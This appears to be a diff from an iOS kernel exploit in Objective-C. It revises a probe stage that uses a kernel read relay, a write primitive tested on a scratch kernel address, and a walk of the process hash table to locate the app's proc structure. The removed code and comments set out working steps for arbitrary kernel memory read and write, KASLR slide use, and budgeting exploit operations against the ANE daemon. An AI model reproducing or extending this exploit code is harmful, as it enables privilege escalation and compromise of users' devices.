@@ -5166,27 +5166,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             uint64_t *marker = (uint64_t *)((uint8_t *)page + 0x300);
             *marker = originalMarker;
 
-            // ═════ READ_SETUP on old budget (~15 loaded ops) ═════
-            // Trigger read relay setup BEFORE rotating the daemon
-            // connection.  This burns the old (degraded) budget on the
-            // write-only relay setup, leaving a fresh budget for KBULK
-            // + F2-B + hash walk + pmap walk.
-            {
-                NSError *rsErr = nil;
-                uint64_t rsTarget = self.scratchAddress + 0x2810;
-                BOOL rsOK = [self prepareReadContextForTarget:rsTarget
-                                                         error:&rsErr];
-                [self emit:[NSString stringWithFormat:
-                    @"READ_SETUP_EXPLICIT target=%@ ok=%d err=%@",
-                    Hex64(rsTarget), rsOK ? 1 : 0,
-                    rsErr.localizedDescription ?: @"none"]];
-                if (!rsOK) {
-                    failure = [NSString stringWithFormat:
-                        @"explicit read relay setup failed: %@",
-                        rsErr.localizedDescription ?: @"unknown"];
-                    break;
-                }
-            }
+            // v86: READ_SETUP_EXPLICIT SKIPPED — it cost 25 ANE loads to
+            // set up the kread64 relay for the hash walk.  But the hash walk
+            // only finds selfProc, which A1 re-discovers via KBULK in
+            // SESSION 2.  The socket carrier (#if 0) is the only consumer,
+            // and it is deferred.  Saving ~25 loads.
+            [self emit:@"READ_SETUP_EXPLICIT SKIP (v86: saves ~25 loads)"];
 
             // ═════ DAEMON ROTATION ═════
             // aned budget is per-daemon-connection (~125 fresh, often
@@ -5225,119 +5210,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 }
             }
 
-            // ═════ F2-B PROOF: reversible scratch window ═════
-            // Now on fresh budget.  Write (1 op) + KBULK readback (free).
-            if (_f2bWriteTemplate) {
-                uint64_t f2bTestAddr = self.scratchAddress + 0x2810;
-                uint64_t f2bTestVal  = 0xF2B0DEAD0000CAFE;
-                NSError *f2bErr = nil;
-                BOOL f2bOK = [self write64F2BAtAddress:f2bTestAddr
-                                                  value:f2bTestVal
-                                                  error:&f2bErr];
-                [self emit:[NSString stringWithFormat:
-                    @"F2B_PROOF target=%@ value=%@ ok=%d err=%@",
-                    Hex64(f2bTestAddr), Hex64(f2bTestVal),
-                    f2bOK ? 1 : 0,
-                    f2bErr.localizedDescription ?: @"none"]];
-                if (f2bOK && bulkActive) {
-                    @try {
-                        uint64_t f2bReadback = 0;
-                        NSError *f2bRbErr = nil;
-                        BOOL f2bRbOK = [self read64AtAddress:f2bTestAddr
-                                                        value:&f2bReadback
-                                                        error:&f2bRbErr];
-                        if (f2bRbOK && f2bReadback == f2bTestVal) {
-                            [self emit:[NSString stringWithFormat:
-                                @"F2B_VERIFIED addr=%@ readback=%@ MATCH",
-                                Hex64(f2bTestAddr), Hex64(f2bReadback)]];
-                        } else {
-                            [self emit:[NSString stringWithFormat:
-                                @"F2B_READBACK addr=%@ got=%@ expected=%@ ok=%d err=%@",
-                                Hex64(f2bTestAddr), Hex64(f2bReadback),
-                                Hex64(f2bTestVal), f2bRbOK ? 1 : 0,
-                                f2bRbErr.localizedDescription ?: @"none"]];
-                        }
-                    } @catch (NSException *e) {
-                        [self emit:[NSString stringWithFormat:
-                            @"F2B_READBACK exception=%@", e.reason]];
-                    }
-                }
-                [_transport checkpointBatchedJournal];
-                [self flushTranscriptDurably];
-            }
+            // v86: F2B_PROOF SKIPPED — proven since v78 (B1 scratch test
+            // confirms it every run in SESSION 2 anyway).  Saves ~2 loads.
+            [self emit:@"F2B_PROOF SKIP (v86: proven since v78)"];
 
-            // --- SESSION 1: hash walk to find proc ---
-            uint64_t descriptor = 0;
-            if (!readWord(target->pidHashDescriptor + self.slide,
-                          &descriptor, @"process hash descriptor")) break;
-            unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
-            [self emit:[NSString stringWithFormat:
-                @"PIDHASH descriptor=%@ shift=%u pid=%d",
-                Hex64(descriptor), shift, getpid()]];
-            if (shift < 32 || shift > 63) {
-                failure = @"process hash descriptor has an invalid shift";
-                break;
-            }
-            uint64_t mask = UINT64_MAX >> shift;
-            uint64_t hashTable =
-                descriptor | UINT64_C(0x00ff000000000000);
-            uint64_t index = SocketPIDHash((uint32_t)getpid()) & mask;
-            [self emit:[NSString stringWithFormat:
-                @"PIDHASH mask=%@ table=%@ idx=%llu bucket=%@",
-                Hex64(mask), Hex64(hashTable),
-                (unsigned long long)index,
-                Hex64(hashTable + index * 8)]];
-            if (mask < 7 || mask > UINT32_MAX ||
-                (mask & (mask + 1)) != 0 ||
-                !IsSocketPreflightPointer(hashTable) ||
-                (hashTable & 7) != 0 ||
-                index > mask) {
-                failure = @"process hash bucket is outside its guarded table";
-                break;
-            }
-            uint64_t rawLink = 0;
-            if (!readWord(hashTable + index * 8, &rawLink,
-                          @"process hash bucket")) break;
-            for (unsigned depth = 0; depth < 16 && rawLink; ++depth) {
-                uint64_t link = SocketPreflightPointer(rawLink);
-                if (!IsSocketPreflightPointer(link) ||
-                    (link & 7) != 0 || link < 0x20)
-                    break;
-                uint64_t pidWord = 0;
-                if (!readWord(link + 0x18, &pidWord,
-                              @"process hash PID")) break;
-                if ((uint32_t)pidWord == (uint32_t)getpid()) {
-                    uint64_t TPtr = 0, procPtr = 0;
-                    if (!readPointer(link + 0x10, &TPtr,
-                                     @"hash cell T pointer") ||
-                        !readPointer(TPtr + 0x20, &procPtr,
-                                     @"hash cell proc pointer"))
-                        break;
-                    selfProc = procPtr;
-                    break;
-                }
-                if (!readWord(link, &rawLink,
-                              @"process hash collision link")) break;
-            }
-            if (!selfProc) {
-                failure = failure ?: @"app PID is absent from its process hash bucket";
-                break;
-            }
-            [self emit:[NSString stringWithFormat:
-                @"HASH_PROC selfProc=%@", Hex64(selfProc)]];
-
-            // v72: pmap walk + aperture test SKIPPED — their only consumers
-            // are the socket carrier (#if 0) and APERTURE_WRITE_TEST which
-            // is write64_max(rootVA, 0) = no-op.  The 6 retargets through
-            // proc_ro→task→map→pmap→rootVA→rootPA caused a kernel panic
-            // in v70 (the read targets a live kernel address via
-            // host_statistics; an unmapped page kills the device).
-            // Re-enable once the socket carrier is live.
+            // v86: SESSION 1 hash walk SKIPPED — it found selfProc via
+            // kread64 (the read relay), but the only consumer was the
+            // socket carrier (#if 0).  A1 in SESSION 2 re-discovers proc
+            // via KBULK reads.  Saves ~10 ops.
+            [self emit:@"HASH_WALK SKIP (v86: A1 re-does via KBULK)"];
 
             // ===== PROBE COMPLETE =====
-            [self emit:[NSString stringWithFormat:
-                @"PROBE_COMPLETE selfProc=%@ (pmap walk deferred)",
-                Hex64(selfProc)]];
+            [self emit:@"PROBE_COMPLETE (v86: hash walk + pmap walk deferred to SESSION 2)"];
             if (bulkActive) {
                 NSError *endErr = nil;
                 [self endBulkReadSessionWithError:&endErr];
